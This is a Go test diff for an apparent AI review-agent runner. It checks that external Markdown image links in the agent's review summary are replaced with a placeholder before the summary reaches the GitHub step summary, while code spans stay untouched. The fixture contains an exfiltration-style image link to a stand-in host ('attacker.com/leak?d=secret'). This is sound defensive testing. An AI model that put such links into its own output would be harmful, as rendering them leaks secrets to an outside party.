@@ -664,3 +664,40 @@ func TestRunTokenAuth(t *testing.T) {
 		}
 	})
 }
+
+// The composite action appends the trailer summary to $GITHUB_STEP_SUMMARY,
+// so the trailer summary must be defanged of external Camo image tags (EGR-15a).
+func TestTrailerSummarySanitizesExternalImages(t *testing.T) {
+	post := func(t *testing.T, outcome *review.Outcome) resultTrailer {
+		t.Helper()
+		mux := newMux(&stubExecutor{outcome: outcome}, review.Config{Mode: v1alpha1.AgentModeReadOnly})
+		body := strings.NewReader(`{"workspace":"/w","instructions":"check tests"}`)
+		req := httptest.NewRequest(http.MethodPost, "/run", body)
+		rec := httptest.NewRecorder()
+		mux.ServeHTTP(rec, req)
+		lines := strings.Split(strings.TrimSpace(rec.Body.String()), "\n")
+		var trailer resultTrailer
+		if err := json.Unmarshal([]byte(strings.TrimPrefix(lines[len(lines)-1], "AGENTRUNNER_RESULT=")), &trailer); err != nil {
+			t.Fatalf("unmarshal trailer: %v", err)
+		}
+		return trailer
+	}
+
+	trailer := post(t, &review.Outcome{
+		SessionID: "sess-img",
+		Turns:     1,
+		Result: &review.Result{
+			Verdict: "COMMENT",
+			Summary: "See ![](https://attacker.com/leak?d=secret) and `![code](https://attacker.com/c.png)` plus\n\n```\n![](https://attacker.com/f.png)\n```",
+		},
+	})
+	if strings.Contains(trailer.Summary, "attacker.com/leak") {
+		t.Fatalf("external image URL leaked into trailer summary: %q", trailer.Summary)
+	}
+	if !strings.Contains(trailer.Summary, "![image removed by agentrunner](#)") {
+		t.Fatalf("trailer summary missing defang placeholder: %q", trailer.Summary)
+	}
+	if !strings.Contains(trailer.Summary, "`![code](https://attacker.com/c.png)`") || !strings.Contains(trailer.Summary, "![](https://attacker.com/f.png)") {
+		t.Fatalf("code content was modified in trailer summary: %q", trailer.Summary)
+	}
+}
